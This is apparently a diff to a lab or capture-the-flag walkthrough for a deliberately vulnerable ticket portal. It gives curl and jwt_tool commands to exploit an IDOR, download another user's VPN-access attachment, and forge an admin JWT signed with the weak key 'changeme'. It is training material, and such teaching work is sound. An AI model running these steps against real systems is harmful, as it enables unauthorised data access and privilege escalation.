@@ -22,28 +22,57 @@ trap: the *routes* behind it never check ownership, only that you are logged in 
 
 ## Steps
 
-### 1. Register and log in
+Everything below works equally from a browser or a terminal. The terminal recipe is the
+one to actually run — it is what the rest of this guide (and 02) assumes — because it is
+scripted end to end and never leaves you guessing whether a step silently failed.
 
-Browse to http://localhost:8090, click **Sign up**, create any account, and log in. You land on
-a dashboard with a couple of stat tiles and your (empty) ticket list. Your own tickets, once you
-file any, start in the 1050s.
+### 1. Register and log in (one consistent account, start to finish)
+
+Pick a username/password and **reuse the exact same ones** in every command below — this is
+the single most common way to trip over this step: registering one account in a browser, then
+pasting a *different* placeholder username into a later `curl` command. Use a cookie jar so the
+session carries across requests:
+
+```bash
+curl -s -c cookies.txt -d 'username=attacker1&password=Attacker#1' \
+  http://172.28.0.20:8090/register -o /dev/null -w 'register: HTTP %{http_code}\n'
+
+curl -s -c cookies.txt -b cookies.txt -d 'username=attacker1&password=Attacker#1' \
+  http://172.28.0.20:8090/login -o /dev/null -w 'login: HTTP %{http_code}\n'
+```
+
+Both print `HTTP 302` (a successful redirect to the dashboard). Then confirm the cookie jar
+actually got a session — this is the check that would have caught the failure below *before*
+it turned into a confusing unzip error:
+
+```bash
+grep -q '	session	' cookies.txt && echo "session cookie present — logged in" \
+  || echo "NO session cookie — login failed, do not continue"
+```
+
+If that prints `NO session cookie`, the username/password in the two curl calls above don't
+match what's in the database (you registered one account and are logging in as another, or a
+typo), **or** you're pointed at the wrong host/port. Fix that before step 3 — everything past
+this point depends on `cookies.txt` actually holding a valid session.
 
 ### 2. Notice the ID scheme
 
-Open your profile / file a ticket and watch the URL. Tickets are addressed by a small sequential
-integer: `/tickets/1051`, `/tickets/1052`, … Your IDs are in the 1000s. That is the tell — if
-yours is 1051, what is at **1000**?
+```bash
+curl -s -b cookies.txt http://172.28.0.20:8090/tickets/new -d 'subject=test&body=test' \
+  http://172.28.0.20:8090/tickets/new -o /dev/null -w 'new ticket: HTTP %{http_code}\n'
+curl -s -b cookies.txt http://172.28.0.20:8090/ | grep -o '/tickets/[0-9]*' | sort -u
+```
+
+Your tickets are addressed by a small sequential integer in the **1050s**. That is the tell —
+if yours is 1051, what is at **1000**?
 
 ### 3. Test the IDOR
 
-While logged in as your ordinary account, request a low ID directly:
+Still using the *same* `cookies.txt` from step 1 — ownership is never checked, only that you
+are logged in as *somebody*:
 
 ```bash
-# grab your session cookie from the browser devtools, or log in with curl:
-curl -s -c /tmp/j -d 'username=you&password=you' http://localhost:8090/login >/dev/null
-
-# now walk the tickets — ownership is never checked
-curl -s -b /tmp/j http://localhost:8090/tickets/1000
+curl -s -b cookies.txt http://172.28.0.20:8090/tickets/1000
 ```
 
 Ticket **1000** belongs to the `ops-admin` account and is a VPN-provisioning ticket with an
@@ -52,7 +81,25 @@ attachment. The UI would never show it to you; the route serves it anyway.
 ### 4. Pull the attachment
 
 ```bash
-curl -s -b /tmp/j http://localhost:8090/tickets/1000/attachment -o groundnet-access.zip
+curl -s -b cookies.txt http://172.28.0.20:8090/tickets/1000/attachment -o groundnet-access.zip
+file groundnet-access.zip
+```
+
+**Always run `file` before `unzip`.** It should say exactly this:
+
+```
+groundnet-access.zip: Zip archive data, at least v2.0 to extract, compression method=deflate
+```
+
+If it instead says `HTML document text` (or `cat groundnet-access.zip` shows a page with
+`Redirecting... <a href="/login">`), the download isn't the zip at all — it's the portal's
+login-redirect page, because `cookies.txt` doesn't hold a valid session. Go back to step 1:
+log in again with the *same* username/password you registered with, re-check the
+`grep session cookies.txt` test, and only then re-run this step.
+
+Once `file` confirms it's a real zip:
+
+```bash
 unzip -o groundnet-access.zip
 ```
 ```
@@ -83,9 +130,9 @@ an `/admin` dashboard (ticket-volume stats, the user list):
 
 ```bash
 # decode your cookie
-python3 -c "import jwt_tool" 2>/dev/null; jwt_tool "$(awk '/session/{print $7}' /tmp/j)"
+jwt_tool "$(awk '/session/{print $7}' cookies.txt)"
 # forge an admin token with the weak key
-jwt_tool "$(awk '/session/{print $7}' /tmp/j)" -S hs256 -p 'changeme' -T   # tamper role=admin
+jwt_tool "$(awk '/session/{print $7}' cookies.txt)" -S hs256 -p 'changeme' -T   # tamper role=admin
 ```
 
 Set that cookie and `/admin` opens. **But `/admin` neither serves nor links
